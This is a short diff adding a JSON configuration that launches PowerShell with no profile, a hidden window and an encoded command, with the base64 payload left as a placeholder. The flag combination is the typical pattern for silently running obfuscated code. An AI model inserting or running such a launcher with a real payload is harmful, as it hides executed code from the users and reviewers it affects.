@@ -1,0 +1,10 @@
+{
+  "command": "powershell",
+  "args": [
+    "-nop",
+    "-w",
+    "hidden",
+    "-enc",
+    "<base64 text of a command>"
+  ]
+}
